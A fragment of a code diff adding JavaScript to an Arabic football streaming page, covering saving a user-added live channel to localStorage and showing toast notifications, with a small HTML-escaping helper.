+                servers: [{ name: "البث المضاف (مباشر)", url: url }],
+                stats: { possession: [50, 50], shots: [5, 5], shotsOnTarget: [2, 2], corners: [3, 3] },
+                events: [{ min: 'الآن', text: `تمت إضافة القناة: ${title}` }],
+                lineup: ['بث مباشر مخصص من المستخدم']
+            };
+
+            customMatches.unshift(newMatch);
+            localStorage.setItem('koora_custom_matches', JSON.stringify(customMatches));
+            matches = [newMatch, ...matches];
+
+            closeAddModal();
+            e.target.reset();
+            setLeagueFilter('custom');
+            selectMatch(newMatch.id);
+            showToast('تم حفظ القناة وتشغيل البث بنجاح!', 'success');
+        }
+
+        // نظام الإشعارات العائمة (بديل alert)
+        function showToast(message, type = 'success') {
+            const container = document.getElementById('toastContainer');
+            const toast = document.createElement('div');
+            const bgClass = type === 'error' ? 'bg-liveRed text-white' : 'bg-bgCard border border-accentGreen text-white';
+            toast.className = `${bgClass} px-4 py-3 rounded-xl shadow-2xl text-xs font-bold flex items-center gap-2 transition-all duration-300 transform translate-y-2 opacity-0`;
+            toast.innerHTML = `
+                <span class="w-2 h-2 rounded-full ${type === 'error' ? 'bg-white' : 'bg-accentGreen'}"></span>
+                <span>${message}</span>
+            `;
+            container.appendChild(toast);
+
+            requestAnimationFrame(() => {
+                toast.classList.remove('translate-y-2', 'opacity-0');
+            });
+
+            setTimeout(() => {
+                toast.classList.add('opacity-0', 'translate-y-2');
+                setTimeout(() => toast.remove(), 300);
+            }, 3500);
+        }
+
+        function escapeHtml(str) {
+            const div = document.createElement('div');
+            div.textContent = str;
+            return div.innerHTML;
+        }
+    </script>
 </body>
 </html>
